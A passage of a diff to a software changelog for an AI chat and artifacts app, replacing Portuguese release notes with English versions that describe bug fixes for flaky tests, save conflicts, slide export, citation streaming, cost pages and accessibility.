-  verifica não mudou.
-- **A construção ao vivo do slide e o peek da barra lateral deixam de falhar de forma intermitente.** O quadro ao vivo
-  do deck só pintava depois de um "pronto" do iframe, e esse aviso podia se perder quando o template chegava no meio
-  da construção e trocava o documento: o slide ficava em branco até o fim. Agora o "pronto" carrega o identificador do
-  documento que o enviou e o ouvinte é registrado antes de o iframe carregar. Na barra lateral, o painel recolhido
-  continuava capturando o ponteiro enquanto deslizava para fora; um ponteiro que chegasse logo depois de desafixar a
-  barra nunca abria (ou perdia) o peek. O painel recolhido agora ignora o ponteiro.
-- **Compartilhar um agente com um grupo de nome longo mostra o erro certo.** O limite de 256 caracteres de um grupo agora
-  é medido depois de converter para minúsculas (como o servidor guarda), e o servidor e o diálogo usam a mesma constante.
-  Antes, 129 caracteres `İ` passavam no diálogo e o servidor recusava ao salvar.
-- **O glossário da documentação voltou a bater com os catálogos da interface.** `docs/glossary.md` ficou
-  desatualizado quando o rótulo `deckStudio.toolbar.present` mudou ("Present (fullscreen)" virou "Present");
-  o passo "Docs translations (G-docs)" da CI falhava. O arquivo foi regenerado com
+- **The changelog gate is green again**: the fragment `jcsn-bundle-cli120.md` used the section `Alterado`, which `scripts/changelog-fragments.mjs` rejects; it now uses `Changed`, and the text did not change.
+- **Flaky chart e2e test** (`client/e2e/message.spec.mjs`, "the chart has a text alternative
+  and a View data table"): Recharts remounts the bars on every frame of the entry animation, and reading
+  the colors in two steps (locate, then read) sometimes hit already-detached nodes (color `""`), failing
+  on `fills.length >= 2`. The read now happens in a single browser task and the test waits, with
+  `expect.poll`, for the 2 series × 4 bars painted in 2 colors before checking that the brand red
+  does not appear. Only the test changes; the component was already correct (0 remounts after the chart settles).
+- **CSS sanitizer linearity test without flakes**: the "~2 MB de CSS malformado" tests compared the time of 1 MB and 2 MB
+  and failed under CPU load (8 of 30 runs with all cores busy), with no real regression. Linearity is now measured by
+  **work**, not by time: `cssScanWork` (`server/sanitizeDsHtml.js`) counts each character the CSS pass reads, including
+  lookahead, and the test requires at most 8 reads per character and at most 5× the reads for 4× the input (linear gives
+  4×, quadratic 16×). A test pins the pass's native search calls (`indexOf`, regex…), so that a new search does not escape
+  the count, and a 5 s cap per 2 MB stays as a safety net. 30 of 30 runs pass under the same load.
+- **Flaky browser test in CI** (`client/src/styles/tokens.browser.test.js`): it failed in
+  about 3 of 4 runs with `ENOTEMPTY: directory not empty, rmdir '<perfil>/Default'`, because
+  the temporary Chrome profile was deleted while Chrome's helper processes (which
+  outlive the main process) were still writing to it. Cleanup now waits for the process's `close`
+  (all helpers terminated), with a time limit and a SIGKILL fallback, removes the temporary
+  directories with retries and only warns, without failing the test, if the removal fails
+  (`tests/helpers/browserProcess.mjs`, tested by `tests/browserProcess.test.mjs`). What the test
+  verifies did not change.
+- **The live slide build and the sidebar peek stop failing intermittently.** The deck's live frame only painted after a
+  "pronto" from the iframe, and that notice could get lost when the template arrived in the middle of the build and swapped
+  the document: the slide stayed blank until the end. Now "pronto" carries the identifier of the document that sent it and
+  the listener is registered before the iframe loads. In the sidebar, the collapsed panel kept capturing the pointer while
+  sliding out; a pointer that arrived right after unpinning the sidebar never opened (or lost) the peek. The collapsed
+  panel now ignores the pointer.
+- **Sharing an agent with a group with a long name shows the right error.** The 256-character limit on a group is now
+  measured after converting to lowercase (as the server stores it), and the server and the dialog use the same constant.
+  Before, 129 `İ` characters passed the dialog and the server refused on save.
+- **The documentation glossary matches the UI catalogs again.** `docs/glossary.md` became
+  outdated when the `deckStudio.toolbar.present` label changed ("Present (fullscreen)" became "Present");
+  the "Docs translations (G-docs)" step in CI was failing. The file was regenerated with
   `node scripts/check-docs-i18n.mjs --glossary`.
-- **O teste do `keepLease` deixa de ser intermitente na CI.** `server/artifactLease.test.ts` esperava 400 ms de
-  relógio real por uma renovação que faz uma ida ao banco, e uma renovação ainda em voo no `stop()` podia gravar
-  depois do reset do teste; sob carga, 3 de 50 execuções falhavam. O intervalo agora é um relógio simulado
-  (um `tick` dispara exatamente uma renovação), as renovações são contadas e aguardadas, e o teste R8 também
-  conta ticks em vez de dormir. Só o teste mudou: o `keepLease` não tinha defeito.
-- **Uma conversa nova em Automático volta a rotear depois de reaberta.** A primeira mensagem criava a conversa com o
-  modelo padrão do catálogo em vez de `auto`; ao reabrir, o cliente restaurava um modelo concreto e os turnos seguintes
-  deixavam de passar pelo roteador. Agora `/api/chat` grava `auto` na conversa quando o turno optou por Automático
-  (`createSession`); um modelo explícito continua gravando o modelo escolhido.
-- **A varredura de compartilhamentos não disputa mais a trava com o agendador de agentes.** As duas usavam a
-  mesma chave de advisory lock (`0x41505234`), então uma pulava a outra quando coincidiam. A varredura agora
-  usa `0x41505235` ("APR5"). Todas as chaves de advisory lock do servidor passam a morar em `server/lockKeys.ts`
-  (valores inalterados); um teste confere que são distintas e que nenhum outro arquivo de `server/` toma um
-  advisory lock com literal, constante local ou expressão.
-- **O smoke (`npm run smoke`, gate G-smoke da CI e smoke pós-deploy) voltou a ler o stream do turno.** Desde que o stream passou a
-  numerar os eventos (`id:` no mesmo bloco do `data:`), `scripts/smoke.mjs` e `scripts/load-test.mjs` descartavam todos os quadros e o
-  check "chat turn" falhava com "stream sem evento meta com sessionId". Os dois scripts agora leem o bloco pelo leitor compartilhado
-  (`shared/sse.ts`), e `server/smoke.script.test.ts` roda o smoke contra o servidor real e o gateway falso dentro da suíte de testes.
-- **Um turno que o servidor perdeu no meio não fica "em andamento" para sempre.** Uma execução cuja concessão
-  (lease) expirou vira `interrupted` na próxima vez que alguém olha o chat (ou na rodada de manutenção), os
-  eventos de uma execução terminada somem após 1 h e as execuções após 30 dias.
-- **O cabeçalho do chat volta a mostrar o gasto da conversa.** Ao tirar o selo de custo mensal, o gasto do chat saiu junto.
-  Agora o cabeçalho mostra só o total desta conversa (o mesmo do "Total do chat" do diálogo de custos, vindo do mesmo
-  ledger), atualiza ao fim de cada resposta, troca ao mudar de conversa, não aparece num chat novo e abre o diálogo de
-  custos por clique ou teclado. O gasto do mês continua só na barra lateral.
-- **Planilhas e documentos deixam de se sobrescrever em silêncio.** Duas abas (ou, com o compartilhamento da
-  2.0.0, o dono e um editor) que salvavam a mesma planilha ou o mesmo documento faziam a última gravação
-  vencer sem aviso, e duas edições com IA gastavam o orçamento do modelo ao mesmo tempo. Agora o salvamento
-  e a edição com IA dizem em qual revisão se basearam; uma base antiga responde 409 `spreadsheet_conflict` /
-  `document_conflict` com a versão atual, e uma segunda edição com IA simultânea responde 409
-  `spreadsheet_busy` / `document_busy` antes de qualquer chamada ao modelo (a reserva dura 120 s, como nos
-  decks). Os estúdios mostram o diálogo "foi alterado em outro lugar" (recarregar a versão salva; "manter a minha e
-  sobrescrever" só aparece para uma edição manual salva, nunca para uma prévia de IA feita sobre a versão antiga)
-  e o aviso de edição em andamento, em pt-BR, en e es. Abas abertas antes do deploy
-  continuam salvando (sem revisão base, só com um aviso no log).
-- **Quem editou por último fica registrado.** Decks, planilhas e documentos guardam `updated_by` (o e-mail de
-  quem gravou) a cada escrita. Migração `0021_artifact_concurrency` (só DDL, com down): colunas `revision`,
-  `tweak_claim` e `tweak_claim_until` em planilhas e documentos, e `updated_by` nas três tabelas. Para
-  reverter, desfaça primeiro as migrações que dependem delas (o down apaga o histórico de revisões).
-- **Fechar o diálogo de conflito devolve o foco ao lugar certo.** Ao aceitar uma prévia de IA, o botão
-  "Aceitar e salvar" fica desabilitado durante o salvamento, então o foco caía no `<body>` antes de o diálogo
-  "foi alterado em outro lugar" (ou "edição em andamento") abrir, e nenhuma forma de fechá-lo (Esc, botões,
-  clique fora) o devolvia a um controle utilizável. Agora todos os caminhos de saída devolvem o foco ao
-  "Aceitar e salvar" enquanto ele existe e, depois de recarregar a versão salva, ao painel de IA do estúdio.
-- **Marcadores de lista no .pptx exportado.** Itens de `ul`/`ol` perdiam o marcador na exportação (o texto e o recuo saíam,
-  mas sem bolinha ou número). Agora cada item vira um parágrafo com marcador nativo do PowerPoint (`buChar` / `buAutoNum`,
-  recuo pendente), respeitando `list-style-type` (inclusive `none`), o nível de aninhamento, o valor do contador do item
-  e a cor do `::marker`. O arquivo continua com objetos nativos, sem imagem.
-- **O .pptx não grava mais o SVG dentro de uma imagem `.png`.** A imagem de reserva de cada SVG do slide agora é um PNG
-  de verdade (o `.svg` vetorial continua ao lado).
-- **Um turno que só cria um deck não mostra mais "Unity Catalog".** O passo de qualquer ferramenta sem família
-  conhecida (como `create_deck`) caía em "Unity Catalog" e ganhava o chip e o ícone dele. Agora só as ferramentas
-  `uc__*` são Unity Catalog; as de artefato (deck, documento, planilha) mostram o ícone do artefato, uma
-  ferramenta desconhecida mostra uma chave inglesa neutra, e nenhuma das duas adiciona chip no cabeçalho
+- **The `keepLease` test is no longer flaky in CI.** `server/artifactLease.test.ts` waited 400 ms of
+  real clock for a renewal that makes one database round trip, and a renewal still in flight at `stop()` could write
+  after the test's reset; under load, 3 of 50 runs failed. The interval is now a simulated clock
+  (one `tick` fires exactly one renewal), renewals are counted and awaited, and the R8 test also
+  counts ticks instead of sleeping. Only the test changed: `keepLease` had no defect.
+- **A new conversation in Auto routes again after being reopened.** The first message created the conversation with
+  the catalog's default model instead of `auto`; on reopening, the client restored a concrete model and later turns
+  stopped going through the router. Now `/api/chat` stores `auto` in the conversation when the turn opted for Auto
+  (`createSession`); an explicit model still stores the chosen model.
+- **The share sweep no longer competes for the lock with the agent scheduler.** Both used the
+  same advisory lock key (`0x41505234`), so one skipped the other when they coincided. The sweep now
+  uses `0x41505235` ("APR5"). All of the server's advisory lock keys now live in `server/lockKeys.ts`
+  (values unchanged); a test checks that they are distinct and that no other file in `server/` takes an
+  advisory lock with a literal, local constant or expression.
+- **The smoke (`npm run smoke`, CI gate G-smoke and post-deploy smoke) reads the turn stream again.** Since the stream started
+  numbering events (`id:` in the same block as `data:`), `scripts/smoke.mjs` and `scripts/load-test.mjs` dropped every frame and the
+  "chat turn" check failed with "stream sem evento meta com sessionId". Both scripts now read the block through the shared reader
+  (`shared/sse.ts`), and `server/smoke.script.test.ts` runs the smoke against the real server and the fake gateway inside the test suite.
+- **A turn the server lost midway no longer stays "em andamento" forever.** A run whose lease expired
+  becomes `interrupted` the next time someone looks at the chat (or in the maintenance round), the
+  events of a finished run disappear after 1 h and the runs after 30 days.
+- **The chat header shows the conversation's spend again.** When the monthly cost badge was removed, the chat's spend went with it.
+  Now the header shows only this conversation's total (the same as the "Total do chat" in the cost dialog, coming from the same
+  ledger), updates at the end of each reply, switches when the conversation changes, does not appear in a new chat and opens the cost
+  dialog by click or keyboard. The month's spend stays only in the sidebar.
+- **Spreadsheets and documents no longer silently overwrite each other.** Two tabs (or, with 2.0.0 sharing, the owner and an
+  editor) saving the same spreadsheet or document made the last write win without warning, and two AI edits spent
+  the model budget at the same time. Now saving and AI editing state which revision they were based on; a stale base
+  answers 409 `spreadsheet_conflict` / `document_conflict` with the current version, and a second simultaneous AI edit
+  answers 409 `spreadsheet_busy` / `document_busy` before any model call (the reservation lasts 120 s, as with
+  decks). The studios show the "foi alterado em outro lugar" dialog (reload the saved version; "manter a minha e
+  sobrescrever" only appears for a saved manual edit, never for an AI preview made on the old version)
+  and the edit-in-progress notice, in pt-BR, en and es. Tabs opened before the deploy
+  keep saving (no base revision, only a warning in the log).
+- **Who edited last is recorded.** Decks, spreadsheets and documents store `updated_by` (the email of
+  whoever wrote) on every write. Migration `0021_artifact_concurrency` (DDL only, with down): columns `revision`,
+  `tweak_claim` and `tweak_claim_until` on spreadsheets and documents, and `updated_by` on the three tables. To
+  revert, first undo the migrations that depend on them (the down deletes the revision history).
+- **Closing the conflict dialog returns focus to the right place.** When accepting an AI preview, the "Aceitar e salvar"
+  button is disabled during saving, so focus fell to `<body>` before the "foi alterado em outro lugar" (or "edição em andamento")
+  dialog opened, and no way of closing it (Esc, buttons,
+  click outside) returned it to a usable control. Now every exit path returns focus to
+  "Aceitar e salvar" while it exists and, after reloading the saved version, to the studio's AI panel.
+- **List bullets in the exported .pptx.** `ul`/`ol` items lost their marker on export (the text and indent came out,
+  but with no bullet or number). Now each item becomes a paragraph with a native PowerPoint marker (`buChar` /
+  `buAutoNum`, hanging indent), respecting `list-style-type` (including `none`), the nesting level, the item's counter
+  value and the `::marker` color. The file still has native objects, no image.
+- **The .pptx no longer writes the SVG inside a `.png` image.** The fallback image for each slide SVG is now a real
+  PNG (the vector `.svg` stays alongside).
+- **Chart slides are now really reviewed by the visual check**: the server check render drew an
+  empty plot area for every chart, so chart slides were not actually reviewed and could come out
+  `passed`. The render host now draws `data-prism-chart` figures with the same chart renderer the
+  client uses (offline, no page script). A slide whose chart region still cannot be drawn (a map
+  without its geometry) is `skipped` with reason `chart_unrendered`, so the deck is `incomplete`,
+  never `passed`.
+- The visual review of `create_deck`, `update_deck` and the studio AI edit (`/tweak`) now draws charts
+  in the language of the turn (the tool paths) or of the request (`Accept-Language` on `/tweak`), like
+  the chat routes. Without a language it falls back to pt.
+- **A turn that only creates a deck no longer shows "Unity Catalog".** The step of any tool with no known family
+  (such as `create_deck`) fell into "Unity Catalog" and got its chip and icon. Now only the
+  `uc__*` tools are Unity Catalog; artifact ones (deck, document, spreadsheet) show the artifact icon, an unknown
+  tool shows a neutral wrench, and neither adds a chip to the header
   (`client/src/components/message/logic.ts`).
 - Stop no longer drops a still-running answer when the chat lookup says the chat is not found or not accessible (404). Only an accessible chat that reports no run (204) counts toward letting go; a 404 shows a notice (pt, en, es) that access to the chat was lost, stops polling and keeps the stream attached.
-- **Marcadores estruturais dentro de código ficam literais no chat.** `{{block:N}}`, `{{toolcall:ID}}`, `{{cite:n}}`,
-  `{{unc:…}}` e `[[…]]` dentro de um trecho de código ou de um bloco cercado agora aparecem como texto, em vez de
-  renderizar um bloco ou um chip de verdade; a cópia e o "ouvir" seguem a mesma regra.
-- **Marcadores de citação incompletos nunca aparecem durante o streaming, qualquer que seja o tamanho.** A retenção
-  do trecho final deixou de usar um limite fixo e passou a seguir a gramática do marcador (até 24 fontes, valor de
-  até 40 caracteres); texto comum depois de `[[` continua aparecendo na hora.
-- **Os menus de ferramentas, estilo e modelo do compositor não ficam mais cortados no topo.** Na tela de novo chat
-  (compositor no meio da página) eles descontam a altura do cabeçalho, viram para baixo quando falta espaço em cima e
-  limitam a altura; no celular a folha respeita a altura da tela.
+- **Structural markers inside code stay literal in the chat.** `{{block:N}}`, `{{toolcall:ID}}`, `{{cite:n}}`,
+  `{{unc:…}}` and `[[…]]` inside a code span or a fenced block now appear as text, instead of
+  rendering an actual block or chip; copy and "ouvir" follow the same rule.
+- **Incomplete citation markers never appear during streaming, whatever their length.** Holding back
+  the trailing fragment no longer uses a fixed limit and follows the marker's grammar (up to 24 sources, value of
+  up to 40 characters); ordinary text after `[[` still appears immediately.
+- **The composer's tools, style and model menus are no longer cut off at the top.** On the new chat screen
+  (composer in the middle of the page) they subtract the header height, flip downward when there is no room above and
+  limit their height; on mobile the sheet respects the screen height.
 
-- **`/cost` não reabre o painel de outra conversa.** Se a resposta de `/cost` chega depois de trocar de conversa, ela é
-  descartada: o painel (e o aviso de erro) só aparecem na conversa que fez o pedido.
-- **O "Result" expandido do Genie One e dos Genie Agents não mostra mais tags HTML cruas.** Os blocos
-  `<details><summary>` viram seções recolhíveis de verdade (aninhadas, com teclado e leitor de tela nativos),
-  comentários de instrução ao agente somem, e tabelas, listas, código e links continuam pelo renderizador
-  de markdown seguro. O conteúdo é filtrado por lista de permissão: `script`, `style`, `img onerror` e demais
-  tags são removidos, nunca injetados. Vale para qualquer resultado de ferramenta com o mesmo formato.
-- **Página Custos mais fiel.** O rodapé mostra a versão/commit do build em execução e a tag de custo da
-  instalação; a parte de IA é rotulada como estimativa a preço de lista e o aviso de que o Lakebase sem tag
-  fica de fora aparece quando é o caso. Cada instalação pode ter um valor de tag próprio
-  (`AI_PRISM_COST_TAG`, padrão = nome do app) e o Lakebase Autoscaling é atribuído pelos UIDs do projeto e da branch do próprio app
-  (`AI_PRISM_LAKEBASE_PROJECT_ID` / `AI_PRISM_LAKEBASE_BRANCH_ID`, ou resolvidos em runtime pela API do
-  Lakebase; sem a branch o Lakebase não é contado, nunca o projeto inteiro; Provisioned: `AI_PRISM_LAKEBASE_INSTANCE_ID`). A cobrança, que é da conta
-  inteira, agora é restrita ao workspace do app. O aviso de Lakebase sem tag só some quando ele é identificado. Teste de regressão: o custo de IA alocado por endpoint-dia nunca passa
-  do custo do endpoint.
-  Sem `DATABRICKS_WORKSPACE_ID` válido a infraestrutura não é consultada (falha fechada) e a página avisa.
-- **O cartão de Membros do projeto não quebra mais em painéis estreitos.** O campo de e-mail/grupo ocupa a largura
-  restante (antes encolhia para ~26 px e o botão Adicionar vazava do cartão); os controles quebram em uma
-  segunda linha e nada ultrapassa o cartão em 1024, 1440 e 390 px. Na lista, nome e tipo ficam na mesma linha,
-  com papel e ações alinhados à direita. O único dono vê "Sair do projeto" desabilitado, com o motivo no tooltip
-  (o servidor já recusava com 409). Só a interface mudou; a semântica de compartilhamento é a mesma.
-- **Marcas de citação parciais não aparecem mais como texto bruto durante o streaming (P9).** A retenção do trecho
-  final agora segue a gramática do parser: ids de fonte são separados por vírgula, então um trecho como `[[S1S1`
-  (que nunca vira marca) é exibido em vez de ficar escondido até o fim do turno, e uma `{` solta no fim também é
-  retida. Os testes cobrem todos os deslocamentos de caractere e de byte UTF-8 de um texto com marcas de fonte e de
-  incerteza. No e2e, o teste de corte por byte percorre o stream numa única chamada à página e o envio do
-  prompt repete preencher + clicar como uma unidade, para não travar num botão Enviar desabilitado em máquina carregada.
-- A aba Artefatos não pinta mais, por um quadro, o estado vazio da lista anterior ao trocar de escopo.
-- **Skills do Unity Catalog (lado do administrador): auditoria completa e liberação sempre alcançável.** Toda mudança
-  detectada na origem agora gera linha de auditoria, inclusive quando a liberação já estava em `changed` e a origem muda
-  de novo; `uc_skill.unrelease` passa a registrar o etag da origem como os demais eventos; `released_by_hash` só guarda
-  o hash com chave (sem `APP_AUDIT_HASH_KEY` fica nulo, porque todo usuário lê a tabela e o hash sem chave seria
-  reversível por dicionário); e uma liberação fixada continua listada, com "Origem indisponível" ou "Não encontrada na
-  origem" e a ação de remover, quando a origem não pode ser lida.
-- **Skills do Unity Catalog: uma liberação ativa nunca some da tela do administrador.** Quando a origem de uma skill
-  liberada deixa de estar na lista configurada, a liberação continua listada, agrupada pela origem, com o aviso
-  "Origem removida da configuração", o estado "Origem indisponível" e a ação de remover a liberação (que nunca precisa
-  da origem). Tirar uma origem da lista é permitido mesmo com liberações ativas: a cópia fixada continua em uso até o
-  administrador removê-la.
-- **O estilo de resposta confirmado não volta para "Padrão" ao reabrir a conversa.** Depois de sair de uma
-  conversa e voltar, o app lia o estilo de uma lista carregada no início; agora o estilo que o servidor aceitou
-  é gravado nessa lista (um salvamento que falha não a altera).
-- **Alvos de toque pequenos:** o nome do projeto na barra lateral tem no mínimo 24 px de altura, e o botão de
-  anexar imagem do painel de IA tem 44 px no celular.
-- **Testes e2e mais estáveis para a versão 2.0.0.** Os testes que falhavam de forma intermitente em execuções
-  completas passam a esperar por condições (o envio do composer, a abertura de cada View, o fim do carregamento
-  de projetos) em vez de tempos fixos, e um teste que dependia do registro de chamadas do servidor de fixtures
-  deixa de falhar ao ser repetido. Nenhum código do produto mudou.
-- **Verificação de i18n da documentação volta a passar.** A chave `models.remove` do glossário deixou de existir com a
-  tabela de modelos nova (o botão de remover virou a chave "Ativo"); o glossário agora cita `models.col.active`, e ganha
-  `shell.share`, `chart.view.table` e `sheetStudio.quick.explain`.
-- **Preferências**: o título "Padrões para novas conversas" aparecia duas vezes; fica só o da seção de padrões (h3), e a ordem dos títulos volta a passar no axe. O padrão do modelo de imagem continua logo abaixo, com o seu próprio rótulo.
-- **Estúdio de planilhas**: números, percentuais e as estatísticas da seleção (Soma, Média, Mín, Máx) agora seguem o idioma da interface (en, pt, es) em vez de sempre usar o formato pt-BR; "Sum: 208,2" vira "Sum: 208.2" em uma interface em inglês. O .xlsx exportado não muda.
-- **Estúdio de planilhas**: a nota do rodapé descreve o arquivo baixado e agora chama a aba exatamente como ela aparece nele ("Instruções de Uso", em qualquer idioma da interface), usando a mesma constante da exportação.
-- **Estúdio de planilhas**: o botão Exportar fica desativado, com uma dica explicando o motivo (en, pt, es), enquanto uma alteração aceita está sendo salva; assim o arquivo baixado e a nota do rodapé sempre falam da mesma aba.
-- **Estúdio de planilhas**: o Exportar também fica desativado durante "Tentar de novo" após uma falha ao salvar (o salvamento passou a marcar o estado ocupado em um só lugar, para o primeiro Aceitar e para a nova tentativa).
-- **Preferências**: o texto de introdução não promete mais padrões por projeto (que ainda não existem); diz apenas que as preferências valem para todas as suas conversas (en, pt, es).
-- **Estúdio de documentos**: o botão Exportar fica desativado, com uma dica explicando o motivo (en, pt, es), enquanto o documento está sendo salvo (Aceitar, Salvar ou "Tentar de novo"). A exportação em Word e Markdown lê o documento salvo, então antes ela podia entregar o texto antigo ao lado de uma prévia já com o texto novo.
-- **Margens do slide: editar um lado não reescreve os outros.** Antes, editar só o "Superior" de um slide com
-  `padding: 2rem 3rem 4rem 5rem` gravava os quatro lados em px lendo `3rem` como 3. Agora só o lado editado é gravado (o
-  próprio `padding-top` etc.) e os outros mantêm o CSS original (rem, em, %, `calc()`). Os campos mostram o valor como foi
-  escrito, e um número sem unidade vale px.
-- **Margens do slide: um valor digitado é uma edição só.** Antes, cada tecla gravava uma edição e uma entrada de
-  desfazer (digitar `40` sobre 96px e desfazer uma vez deixava `4px`). Agora o campo guarda um rascunho enquanto se digita e
-  grava uma única edição ao sair do campo ou com Enter; Esc descarta o rascunho. Valor igual ao atual ou inválido não grava
-  nada nem deixa o slide como alterado.
-- **Ajustes de acessibilidade, custo e cache antes da 2.0.0.** O popover de ferramentas do compositor agora limita a altura
-  ao espaço acima do botão e abre para baixo quando falta espaço, então o foco do teclado nunca sai da tela em janelas
-  baixas. Ao abrir um estúdio (apresentação, planilha ou documento) pelo teclado, o foco vai para o painel do estúdio e,
-  ao fechar, volta ao cartão que o abriu. Todos os `placeholder` agora usam a cor `--faint` (contraste mínimo de 4,5:1 nos
-  dois temas). O texto de custo usa um só termo nos três idiomas, "estimativa a preço de lista", e diz que descontos
-  negociados não estão incluídos. Os arquivos com hash em `/assets` passam a sair com `Cache-Control: public,
-  max-age=31536000, immutable`, e o `index.html` com `no-cache`.
-- **Editor de apresentações mais limpo no celular e na árvore de camadas.** Em telas estreitas (como 390 px), o rótulo
-  "Apresentador" das notas agora fica acima do campo de texto, em largura total, e deixa de ser cortado; no desktop o
-  layout não muda. Na árvore de camadas, cada linha mostra só o nome localizado do elemento: a etiqueta HTML bruta
-  (`section`, `div`, `h1`...) saiu da vista e continua disponível como dica ao passar o mouse sobre a linha.
-- **Testes e2e estáveis em máquinas lentas (CI).** Quatro testes dependiam de tempo: o da barra lateral recolhida
-  agora afasta o ponteiro do trilho antes de verificar que o painel está recolhido; o das ferramentas usa uma política
-  simulada com estado (a aba relê a política depois de salvar); o do gráfico espera as cores das barras serem pintadas;
-  e o do editor de slides repete as leituras enquanto o iframe é substituído. Nenhum código do produto muda.
-- **Testes e2e estáveis em máquinas lentas (CI), segunda rodada.** O teste do painel de slides ancorado (1440 px) espera a
-  barra lateral recolher antes de clicar ao lado do painel (antes o clique caía numa conversa da barra e navegava), e todas
-  as leituras do slide no editor de design passam por um leitor que tolera a troca do iframe. Nenhum código do produto muda.
-- **Trocar de conversa não perde mais edições não salvas de um estúdio.** Ao escolher outra conversa na barra lateral,
-  abrir "Nova conversa" (inclusive dentro de um projeto, a partir da Home, de Projetos ou de Agentes), usar "Criar com
-  Claude" ou voltar/avançar no navegador, qualquer estúdio com trabalho não salvo (apresentação em modo de edição ou
-  documento) agora passa pelo próprio aviso Salvar / Descartar / Cancelar antes da navegação. Cancelar (ou um salvamento
-  que falha) mantém a conversa, o rascunho e a URL como estavam; descartar ou salvar leva à conversa pedida. Estúdios sem
-  alterações fecham sem aviso, como antes. No Voltar/Avançar do navegador, que não pode ser cancelado, a URL da conversa
-  aberta é restaurada quando o trabalho é mantido.
+- **`/cost` does not reopen another conversation's panel.** If the `/cost` response arrives after switching conversations, it is
+  discarded: the panel (and the error notice) only appear in the conversation that made the request.
+- **The expanded "Result" of Genie One and Genie Agents no longer shows raw HTML tags.** The
+  `<details><summary>` blocks become real collapsible sections (nested, with native keyboard and screen reader support),
+  instruction comments to the agent disappear, and tables, lists, code and links still go through the safe markdown
+  renderer. The content is filtered by an allowlist: `script`, `style`, `img onerror` and other
+  tags are removed, never injected. Applies to any tool result with the same format.
+- **More faithful Costs page.** The footer shows the version/commit of the running build and the installation's cost
+  tag; the AI part is labeled as an estimate at list price and the notice that untagged Lakebase
+  is left out appears when applicable. Each installation can have its own tag value
+  (`AI_PRISM_COST_TAG`, default = app name) and Lakebase Autoscaling is attributed by the UIDs of the app's own project and branch
+  (`AI_PRISM_LAKEBASE_PROJECT_ID` / `AI_PRISM_LAKEBASE_BRANCH_ID`, or resolved at runtime by the
+  Lakebase API; without the branch Lakebase is not counted, never the whole project; Provisioned: `AI_PRISM_LAKEBASE_INSTANCE_ID`). Billing, which is account-wide,
+  is now restricted to the app's workspace. The untagged-Lakebase notice only goes away when it is identified. Regression test: the AI cost allocated per endpoint-day never exceeds
+  the endpoint's cost.
+  Without a valid `DATABRICKS_WORKSPACE_ID` the infrastructure is not queried (fail closed) and the page warns.
+- **The project Members card no longer breaks in narrow panels.** The email/group field takes the
+  remaining width (it used to shrink to ~26 px and the Add button leaked out of the card); the
+  controls wrap onto a second line and nothing overflows the card at 1024, 1440 and 390 px. In the
+  list, name and type share a line, with role and actions aligned to the right. The sole owner sees
+  "Sair do projeto" disabled, with the reason in the tooltip (the server already refused with 409).
+  Only the interface changed; the sharing semantics are the same.
+- **Partial citation marks no longer appear as raw text during streaming (P9).** Holding back the
+  trailing fragment now follows the parser's grammar: source ids are comma-separated, so a fragment
+  like `[[S1S1` (which never becomes a mark) is displayed instead of being hidden until the end of
+  the turn, and a stray `{` at the end is also held back. The tests cover every character and UTF-8
+  byte offset of a text with source and uncertainty marks. In e2e, the byte-cut test walks the stream
+  in a single call to the page and the prompt submit repeats fill + click as a unit, so it does not
+  hang on a disabled Send button on a loaded machine.
+- The Artifacts tab no longer paints, for one frame, the previous list's empty state when switching scope.
+- **Unity Catalog skills (admin side): complete audit and always-reachable release.** Every change
+  detected at the source now produces an audit row, including when the release was already in `changed` and the source changes
+  again; `uc_skill.unrelease` now records the source's etag like the other events; `released_by_hash` only stores
+  the keyed hash (without `APP_AUDIT_HASH_KEY` it is null, because every user reads the table and an unkeyed hash would be
+  reversible by dictionary); and a pinned release remains listed, with "Origem indisponível" or "Não encontrada na
+  origem" and the remove action, when the source cannot be read.
+- **Unity Catalog skills: an active release never disappears from the administrator screen.** When the source of a released
+  skill is no longer in the configured list, the release stays listed, grouped by source, with the notice
+  "Origem removida da configuração", the state "Origem indisponível" and the action to remove the release (which never needs
+  the source). Removing a source from the list is allowed even with active releases: the pinned copy stays in use until the
+  administrator removes it.
+- **The confirmed response style does not go back to "Padrão" when reopening the conversation.** After leaving a
+  conversation and coming back, the app read the style from a list loaded at startup; now the style the server
+  accepted is written to that list (a failed save does not change it).
+- **Small touch targets:** the project name in the sidebar is at least 24 px tall, and the
+  attach image button of the AI panel is 44 px on mobile.
+- **More stable e2e tests for version 2.0.0.** Tests that failed intermittently in full runs now wait for conditions (the
+  composer send, the opening of each View, the end of project loading) instead of fixed times, and a test that depended on
+  the fixture server's call log stops failing when repeated. No product code changed.
+- **The documentation i18n check passes again.** The glossary key `models.remove` no longer exists with the new models
+  table (the remove button became the "Ativo" key); the glossary now cites `models.col.active`, and gains
+  `shell.share`, `chart.view.table` and `sheetStudio.quick.explain`.
+- **Preferences**: the title "Padrões para novas conversas" appeared twice; only the one for the defaults section (h3) remains, and the heading order passes axe again. The image model default stays right below, with its own label.
+- **Spreadsheet studio**: numbers, percentages, and the selection statistics (Sum, Average, Min, Max) now follow the interface language (en, pt, es) instead of always using the pt-BR format; "Sum: 208,2" becomes "Sum: 208.2" in an English interface. The exported .xlsx does not change.
+- **Spreadsheet studio**: the footer note describes the downloaded file and now names the sheet exactly as it appears in it ("Instruções de Uso", in any interface language), using the same constant as the export.
+- **Spreadsheet studio**: the Export button is disabled, with a tooltip explaining why (en, pt, es), while an accepted change is being saved; this way the downloaded file and the footer note always refer to the same sheet.
+- **Spreadsheet studio**: Export is also disabled during "Tentar de novo" after a save failure (saving now marks the busy state in a single place, for the first Accept and for the retry).
+- **Preferences**: the intro text no longer promises per-project defaults (which do not exist yet); it only says that preferences apply to all of your conversations (en, pt, es).
+- **Document studio**: the Export button is disabled, with a hint explaining why (en, pt, es), while the document is being saved (Accept, Save or "Tentar de novo"). Word and Markdown export reads the saved document, so before it could deliver the old text next to a preview already showing the new text.
+- **Slide margins: editing one side does not rewrite the others.** Before, editing only the "Superior" of a slide with
+  `padding: 2rem 3rem 4rem 5rem` wrote all four sides in px, reading `3rem` as 3. Now only the edited side is written (the
+  `padding-top` itself, etc.) and the others keep the original CSS (rem, em, %, `calc()`). The fields show the value as
+  written, and a number without a unit is px.
+- **Slide margins: a typed value is a single edit.** Before, each keystroke wrote an edit and an undo entry
+  (typing `40` over 96px and undoing once left `4px`). Now the field keeps a draft while typing and
+  writes a single edit on leaving the field or with Enter; Esc discards the draft. A value equal to the current one or invalid writes
+  nothing and does not leave the slide marked as changed.
+- **Accessibility, cost and cache adjustments before 2.0.0.** The composer's tools popover now limits its height
+  to the space above the button and opens downward when there is no room, so keyboard focus never leaves the screen in
